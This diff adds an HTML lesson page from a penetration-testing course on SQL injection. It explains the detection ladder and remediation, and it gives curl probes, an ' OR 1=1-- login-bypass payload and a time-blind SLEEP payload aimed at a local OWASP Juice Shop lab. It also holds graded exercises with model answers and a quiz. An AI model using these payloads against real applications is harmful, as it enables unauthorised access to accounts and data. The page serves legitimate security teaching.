@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.2 · WSTG-INPV-05 · SQL injection fundamentals</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.2</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.2 · WSTG-INPV-05</p>
+<h1>SQL injection fundamentals</h1>
+<p class="subtitle">Your input stops being data and becomes part of the query the database runs.</p>
+<div class="meta">
+  <span><b>Time</b> ~50 min</span>
+  <span><b>You'll be able to</b> detect SQL injection with a single canary, climb the detection ladder from error to blind, and prove it with data or a login bypass</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/01-SQL_Injection/">WSTG-INPV-05 (latest 11.1)</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> SQL injection is the finding that ends an engagement early — one injectable parameter can mean the whole customer database, every password hash, and often the host itself. It is near the top of the OWASP list for a reason, and clients take it seriously, so your evidence has to be clean and your impact statement precise.
+  <strong>Interviews:</strong> "How do you test for SQLi and how do you confirm it without a scanner?" is a core screening question. The ladder — error-based → UNION → boolean-blind → time-blind — is the structure that proves you understand it, not just run <code>sqlmap</code>.
+  <strong>OSCP / engagements:</strong> SQLi is a classic web-to-shell path — dump credentials, log in, escalate, or write a file. It is on almost every vulnerable web box.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (1.7, 1.6 &amp; 7.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 1.7 you fingerprinted the database as SQLite. Why does the database engine change your payloads?</li>
+    <li>From 1.6, which inputs reach a query — only visible form fields, or also headers, cookies and JSON keys?</li>
+    <li>In 7.1 the bug was unencoded output into HTML. What is the analogous mistake that causes SQLi?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. Comment syntax, string functions, version queries and time-delay functions all differ by engine (covered next lesson) — SQLite has no <code>SLEEP()</code>, for example. 2. Anything the server reads and places in a query — a <code>User-Agent</code>, a cookie, a JSON value — can be injectable, not just the search box. 3. Unsanitised input <em>concatenated into a query string</em> instead of being passed as a bound parameter; same root shape as XSS, different interpreter.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: data crossing into code</h2>
+<p>SQL injection happens when user input is joined into a SQL statement as <strong>text that the database then parses as part of the command</strong>. The developer meant your input to be a value — an email, a product ID — but because it was concatenated into the query string rather than bound as a parameter, a well-placed quote lets you end the value early and append your own SQL. From there you can change the query's logic (<code>OR 1=1</code> to make a <code>WHERE</code> always true), read other tables (<code>UNION SELECT</code>), or ask the database questions one bit at a time when it shows you nothing (blind). The discipline that matters is the <strong>detection ladder</strong>: start with the smallest canary, read what the app does, and only climb to heavier techniques when the lighter ones give no signal. That ladder is also your stop condition — you can only call a parameter "not injectable" once you've worked down it.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every parameter that could reach a query.</p>
+<div class="method">
+  <div class="mhead">Test for SQL injection — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify inputs that are concatenated into SQL statements, and determine whether you can alter the query's logic or structure to read, modify, or bypass authentication against data the application never meant to expose.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Any parameter that feeds a lookup, filter, login, or sort: <code>id=</code>, search <code>q=</code>, <code>category=</code>, login email/username, <code>ORDER BY</code> columns, and values hidden in headers, cookies and JSON bodies. Tells include database error strings in the response, a numeric ID that changes results, and a login form. Confirm the engine first (from 1.7) so your syntax matches — the dialect decides comments and functions.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Inject a single quote <code>'</code> and read the response. A database error, a 500, or a changed result means the quote reached the parser. Pair it with the classic logic probe: compare <code>' OR 1=1-- </code> against <code>' AND 1=2-- </code> — if the two responses differ, the input is being evaluated as SQL.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Climb the ladder. <em>Error-based:</em> read leaked messages. <em>UNION-based:</em> find the column count with <code>ORDER BY n</code> / <code>UNION SELECT NULL,…</code> and pull data into the response (next lesson). <em>Boolean-blind:</em> when only the behaviour changes, ask true/false questions. <em>Time-blind:</em> when nothing visibly changes, use a delay function (<code>SLEEP</code>, <code>WAITFOR</code>, <code>pg_sleep</code>) and measure the response time. <em>Out-of-band</em> if even timing is unreliable.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Extract something only injection could give: the database version, a row from another table, or an authenticated session from a login bypass. Capture the exact request, the payload, and the response proving the data or the bypass. A reproducible differential (true vs false) is itself solid proof for blind cases.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A WAF block page that looks like an error but is just filtering; a generic 500 from an unrelated crash; client-side validation rejecting the quote before it's ever sent (bypass it in a proxy); and a reflected quote that appears in the page but never reaches the database. Timing noise can also fake a time-based positive — repeat and compare.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You've tested the parameter with a quote and logic probes, tried the string and numeric forms, climbed through UNION, boolean and time-based techniques in the correct dialect, and defeated any client-side filter — and every result is stable and consistent with parameterised queries. Only then record the parameter as not injectable.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Full read and often write access to the application's data — every customer record and password hash — plus authentication bypass, and on many engines file read/write or command execution that leads to host compromise. It is frequently the single finding that compromises the entire application.</div></div>
+</div>
+
+<h2><span class="num">03</span>The detection ladder, and what the database really runs</h2>
+<p>When you inject <code>' OR 1=1-- </code> into a login's email field, you aren't "guessing a password" — you are rewriting the <code>WHERE</code> clause so it matches the first row in the table. Seeing the before and after makes the whole class click.</p>
+<table>
+  <thead><tr><th>Rung</th><th>When you use it</th><th>The probe</th></tr></thead>
+  <tbody>
+    <tr><td><b>Error-based</b></td><td>The app leaks DB errors</td><td><code>'</code> → read the error; it often names the engine and query</td></tr>
+    <tr><td><b>UNION-based</b></td><td>Query results are shown on the page</td><td><code>' UNION SELECT NULL,NULL-- </code> after finding the column count</td></tr>
+    <tr><td><b>Boolean-blind</b></td><td>No data/errors, but behaviour differs</td><td><code>' AND 1=1-- </code> vs <code>' AND 1=2-- </code> — compare responses</td></tr>
+    <tr><td><b>Time-blind</b></td><td>Response never changes visibly</td><td><code>' OR SLEEP(5)-- </code> — measure the delay (dialect-specific)</td></tr>
+  </tbody>
+</table>
+<p class="muted">The <code>-- </code> (two dashes and a space) comments out the rest of the original query — including the password check in a login — so only your condition is evaluated. In Juice Shop's login, <code>' OR 1=1-- </code> in the email field logs you in as the first user in the table, which happens to be the administrator.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="The developer's intended login query versus the query the database actually runs once a payload is injected into the email field">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Same template, two very different queries</text>
+
+  <rect x="30" y="40" width="580" height="86" rx="8" fill="none" stroke="var(--rule)"/>
+  <text x="44" y="60" font-weight="700" fill="var(--muted)" font-size="11">WHAT THE DEVELOPER WROTE (template)</text>
+  <text x="44" y="84" font-family="var(--mono)" font-size="12" fill="var(--ink)">SELECT * FROM Users WHERE email='</text>
+  <text x="360" y="84" font-family="var(--mono)" font-size="12" fill="var(--accent)">[input]</text>
+  <text x="414" y="84" font-family="var(--mono)" font-size="12" fill="var(--ink)">' AND pass='...'</text>
+  <text x="44" y="108" fill="var(--muted)" font-size="11">input is meant to be a value — an email address, nothing more</text>
+
+  <text x="320" y="146" text-anchor="middle" fill="var(--muted)" font-size="18">↓ inject  <tspan font-family="var(--mono)" fill="var(--accent)" font-size="13">' OR 1=1-- </tspan></text>
+
+  <rect x="30" y="160" width="580" height="92" rx="8" fill="var(--accent)" opacity="0.08" stroke="var(--accent)"/>
+  <text x="44" y="180" font-weight="700" fill="var(--accent)" font-size="11">WHAT THE DATABASE ACTUALLY RUNS</text>
+  <text x="44" y="204" font-family="var(--mono)" font-size="12" fill="var(--ink)">SELECT * FROM Users WHERE email='' </text>
+  <text x="330" y="204" font-family="var(--mono)" font-size="12" fill="var(--accent)" font-weight="700">OR 1=1</text>
+  <text x="392" y="204" font-family="var(--mono)" font-size="12" fill="var(--muted)">-- ' AND pass='...'</text>
+  <text x="44" y="228" fill="var(--ink)" font-size="11"><tspan font-weight="700">OR 1=1</tspan> is always true → returns every row; the first is the admin</text>
+  <text x="44" y="244" fill="var(--muted)" font-size="11">the <tspan font-family="var(--mono)">-- </tspan> comments out the password check entirely</text>
+
+  <text x="624" y="206" text-anchor="end" fill="var(--muted)" font-size="18">💥</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — bypass Juice Shop's login with SQLi</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop in Docker (<code>docker run --rm -p 3000:3000 bkimminich/juice-shop</code> — run it inside <code>wsl</code> if <code>docker</code> isn't on your Windows PATH). All probes use <code>curl.exe</code> from PowerShell; mirror them in Burp Repeater if you prefer a GUI. The login form posts JSON to <code>/rest/user/login</code> — a real SQLi sink.</p></div>
+
+<ol class="steps">
+  <li><b>Fire the single-quote canary (beat 3)</b>
+<pre><code><span class="c"># -i shows response headers + body; the ' in the email probes the SQL string context</span>
+curl.exe -s -i "http://localhost:3000/rest/user/login" -H "Content-Type: application/json" --data "{\"email\":\"test'\",\"password\":\"x\"}"</code></pre>
+<p class="explain">One quote is the whole opening move. If the query is built by concatenation, that quote unbalances it and the app returns a <code>500</code> or a database error — the signal that your input reached the SQL parser. No error here would push you toward boolean or time-based tests instead.</p></li>
+
+  <li><b>Confirm it's evaluated as logic, not text</b>
+<pre><code><span class="c"># an always-true condition should change the outcome vs an always-false one</span>
+curl.exe -s "http://localhost:3000/rest/user/login" -H "Content-Type: application/json" --data "{\"email\":\"' AND 1=2-- \",\"password\":\"x\"}"</code></pre>
+<p class="explain">Compare this <code>AND 1=2</code> (false) run against an <code>OR 1=1</code> (true) run. If the two behave differently, the database is evaluating your condition — that differential is the core proof of injection and is exactly how you confirm a <em>blind</em> case where nothing is printed.</p></li>
+
+  <li><b>Bypass the login (the payload)</b>
+<pre><code><span class="c"># ' closes the email string, OR 1=1 matches every row, -- comments out the password check</span>
+curl.exe -s "http://localhost:3000/rest/user/login" -H "Content-Type: application/json" --data "{\"email\":\"' OR 1=1-- \",\"password\":\"anything\"}"</code></pre>
+<p class="explain">This rewrites the <code>WHERE</code> clause so it returns the first user in the table. Juice Shop responds with that user's authentication token — you are now logged in as the administrator without a password. That's an authentication-bypass finding, not just a detection.</p></li>
+
+  <li><b>Confirm it's real (beat 5)</b>
+<pre><code><span class="c"># decode the JWT you got back, or call an authed endpoint with it</span>
+curl.exe -s "http://localhost:3000/rest/user/whoami" -H "Authorization: Bearer &lt;token&gt;"</code></pre>
+<p class="explain">The finding is not the error message — it's that you hold a valid session for an account you never had credentials to. <code>whoami</code> returning the admin's email is your evidence. Capture the login request, the payload, and this response for the report.</p></li>
+
+  <li><b>Test a second sink — the product search</b>
+<pre><code><span class="c"># the REST search feeds a query too; a quote here also breaks it</span>
+curl.exe -s -i "http://localhost:3000/rest/products/search?q=apple'"</code></pre>
+<p class="explain">One injectable parameter is rarely alone. The search endpoint builds a SQL query from <code>q=</code>; a trailing quote throws a SQLite error that confirms a second, data-exposing sink — the one you'll turn into a <code>UNION</code> data dump next lesson. Always test every parameter, not just the first that fires.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You probed with a quote, confirmed logic evaluation with a true/false differential, bypassed authentication, and found a second sink. Had every parameter returned stable, identical results to your quote and logic probes — the signature of parameterised queries — you would record them as not injectable. They didn't, so you have an auth-bypass finding plus a data-exposure lead, both documented with request, payload, and proof.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the probe and the payloads</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='curl.exe -s "http://localhost:3000/rest/user/login" -H "Content-Type: application/json" --data "{\"email\":\"test&apos;\",\"password\":\"x\"}"'>
+    <p class="task-text"><b>1.</b> Send the single-quote detection canary to Juice Shop's login endpoint.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"curl|Invoke-WebRequest", "ok":"Makes the request", "miss":"Use curl.exe"},
+        {"re":"login|user/login", "ok":"Targets the login sink", "miss":"Hit /rest/user/login"},
+        {"re":"'", "ok":"Injects a single-quote canary", "miss":"Put a single quote ' in a value to probe the SQL context"} ]
+    </script>
+    <p class="model-note">The quote is the whole first move — an unbalanced string is what throws the error.</p>
+  </div>
+  <div class="task" data-model="' OR 1=1-- ">
+    <p class="task-text"><b>2.</b> Write a login-bypass payload for the email field (break the string, force true, comment the rest).</p>
+    <script type="application/json" class="checks">
+      [ {"re":"'", "ok":"Breaks out of the string", "miss":"Start with a single quote"},
+        {"re":"or\\s+1\\s*=\\s*1|or\\s+'1'\\s*=\\s*'1'", "ok":"Adds an always-true condition", "miss":"Add an always-true OR condition like OR 1=1"},
+        {"re":"--|#", "ok":"Comments out the password check", "miss":"Terminate with -- or # so the rest of the query is ignored"} ]
+    </script>
+    <p class="model-note">In Juice Shop this returns the first row — the admin — and hands you their token.</p>
+  </div>
+  <div class="task" data-model="' OR SLEEP(5)-- ">
+    <p class="task-text"><b>3.</b> Write a time-based blind probe for when the response never changes visibly.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"'", "ok":"Breaks out of the string", "miss":"Open with a single quote"},
+        {"re":"sleep|waitfor|pg_sleep|dbms_lock|benchmark", "ok":"Uses a time-delay function", "miss":"Use a delay function (SLEEP / WAITFOR / pg_sleep) to measure"},
+        {"re":"--|#|/\\*", "ok":"Comments out the rest", "miss":"Terminate with a comment"} ]
+    </script>
+    <p class="model-note">Which delay function to use depends on the engine — that's next lesson. SQLite has none, so you'd fall back to boolean-blind there.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. What is the root cause of SQL injection?</p>
+    <ol class="q-options">
+      <li>The database is running an outdated version</li>
+      <li>Input is concatenated into a query instead of being bound as a parameter</li>
+      <li>The connection to the database is not encrypted</li>
+      <li>Too many rows are returned by the query</li>
+    </ol>
+    <div class="q-explain">When input is joined into the query string, a quote lets it break out of the value and become part of the SQL command. Parameterised queries keep data as data.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. You inject a single quote and get a database error. What does that tell you?</p>
+    <ol class="q-options">
+      <li>Your input reached the SQL parser and unbalanced the query — a strong injection signal</li>
+      <li>The server has crashed permanently</li>
+      <li>The parameter is definitely safe</li>
+      <li>The database is read-only</li>
+    </ol>
+    <div class="q-explain">An error from one quote means the input is being parsed as SQL. It's the first rung of the ladder — now confirm with a logic differential.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. The page shows no data and no errors, but <code>' AND 1=1-- </code> and <code>' AND 1=2-- </code> return different content. What type is this?</p>
+    <ol class="q-options">
+      <li>UNION-based injection</li>
+      <li>Error-based injection</li>
+      <li>No injection at all</li>
+      <li>Boolean-blind injection</li>
+    </ol>
+    <div class="q-explain">When only the behaviour differs between a true and false condition, you're in boolean-blind territory — you extract data one yes/no answer at a time.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. Why does <code>' OR 1=1-- </code> log you in without a password?</p>
+    <ol class="q-options">
+      <li>It brute-forces the password hash</li>
+      <li>It disables the login form via JavaScript</li>
+      <li>It makes the WHERE clause always true and comments out the password check</li>
+      <li>It resets the admin's password to blank</li>
+    </ol>
+    <div class="q-explain"><code>OR 1=1</code> matches every row so the first is returned, and <code>-- </code> comments out the <code>AND pass='…'</code> clause so it's never evaluated.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. A time-based probe <code>' OR SLEEP(5)-- </code> gives inconsistent delays across repeats. What do you do?</p>
+    <ol class="q-options">
+      <li>Report it as confirmed SQLi immediately</li>
+      <li>Repeat and compare — timing noise can fake a positive, so a single slow response isn't proof</li>
+      <li>Increase the sleep to 60 seconds and trust the first result</li>
+      <li>Conclude the parameter is safe after one test</li>
+    </ol>
+    <div class="q-explain">Network and load jitter can mimic a delay. Time-based results need repeated, consistent measurements before you rely on them.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 1.7)</span> Why confirm the database engine before writing payloads?</p>
+    <ol class="q-options">
+      <li>Comment syntax, string functions and delay functions differ by engine</li>
+      <li>Different engines use different TCP ports for HTTP</li>
+      <li>The engine decides the page's character encoding</li>
+      <li>Only MySQL databases can be injected at all</li>
+    </ol>
+    <div class="q-explain">SQLite, MySQL, MSSQL, PostgreSQL and Oracle differ in comments, version queries and time functions. The architecture map from 1.7 tells you which dialect to speak.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">7. <span class="muted">(from 7.1)</span> How is SQLi the same <em>shape</em> of bug as XSS?</p>
+    <ol class="q-options">
+      <li>Both only affect single-page applications</li>
+      <li>Both are fixed by using HTTPS</li>
+      <li>Both are untrusted input crossing into an interpreter — SQL for one, the browser for the other</li>
+      <li>Both require stealing a session cookie first</li>
+    </ol>
+    <div class="q-explain">Injection is injection: data that should stay data is parsed as code. XSS targets the browser's HTML/JS parser; SQLi targets the database's query parser.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is SQL injection and why does it happen?</p>
+  <p class="ivsay">"It's when user input is concatenated into a SQL statement so the database parses part of my input as the command, not as a value. The root cause is building queries by string-joining instead of binding parameters — a quote lets me close the value and append my own SQL. From there I can change the logic, read other tables, or bypass a login."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test a parameter for SQLi by hand?</p>
+  <p class="ivsay">"I start with a single quote and read the response for an error or a changed result. Then I confirm it's evaluated as logic with a true/false differential — <code>OR 1=1</code> versus <code>AND 1=2</code>. If there's no visible data I climb the ladder: UNION when results are shown, boolean-blind when only behaviour changes, time-based with a delay function when nothing changes, in the right dialect for the engine. I confirm by pulling the version or a row, or by bypassing a login, and I capture the request, payload and response."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">A quote triggers a 500. Is that definitely SQLi?</p>
+  <p class="ivsay">"Not definitely — a generic 500 can come from an unrelated crash, and a block page from a WAF can look like an error while actually just filtering. I confirm by proving the database evaluates my logic: a stable true/false differential, a UNION that returns my chosen value, or a time delay I can reproduce. One error message is a lead; a reproducible differential is the proof."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How is SQLi fixed, and why does the fix actually work?</p>
+  <p class="ivsay">"Parameterised queries — prepared statements — are the fix: the query structure is sent to the database first and the input is bound separately as data, so it can never change the command, no matter what characters it contains. Use an ORM or stored procedures that bind properly, apply least-privilege database accounts so a successful injection can't read everything, and keep input validation and WAFs as defence-in-depth. Escaping alone is fragile; binding removes the data/code boundary problem entirely."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">You confirm SQLi in a search box but the page shows no query output. What next?</p>
+  <p class="ivsay">"No visible output means I switch off UNION and go blind. First boolean — <code>AND 1=1</code> vs <code>AND 1=2</code> — and if the response differs I extract data bit by bit with conditions on substrings. If the response never changes, I go time-based with the engine's delay function and measure, repeating to rule out jitter. Either way I can still dump the version and table data; I just automate the extraction once I've proven the channel by hand."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run steps 1–4 and paste the login response that returns an admin token for <code>' OR 1=1-- </code>. We'll decode the JWT together, rate the auth-bypass finding, and talk through how you'd phrase "full authentication bypass via SQL injection" in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/01-SQL_Injection/">WSTG-INPV-05 — Testing for SQL Injection</a> (latest numbering 11.1). ~15 minutes. Read the "Standard" and "Union Query" detection sections now; the per-engine subpages are the whole of the next lesson. <span class="muted">(Note: the WSTG "latest" guide renumbered this chapter — SQL Injection is now section 01, not 04.)</span></p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/sql-injection/lab-login-bypass">SQL injection vulnerability allowing login bypass</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/sql-injection/lab-retrieve-hidden-data">SQL injection in WHERE clause allowing retrieval of hidden data</a> <span class="lvl lvl-A">Apprentice</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/sqlinjectionintroduction">SQL Injection Introduction</a> <span class="tier tier-F">Free</span> &nbsp;·&nbsp; <a href="https://tryhackme.com/room/sqlinjectionlm">SQL Injection</a> <span class="tier tier-F">Free</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0001-reflected-stored-xss.html">← 7.1 · Reflected &amp; stored XSS</a>
+  <a href="0003-sql-injection-by-database.html">Next: 7.3 · SQL injection by database →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
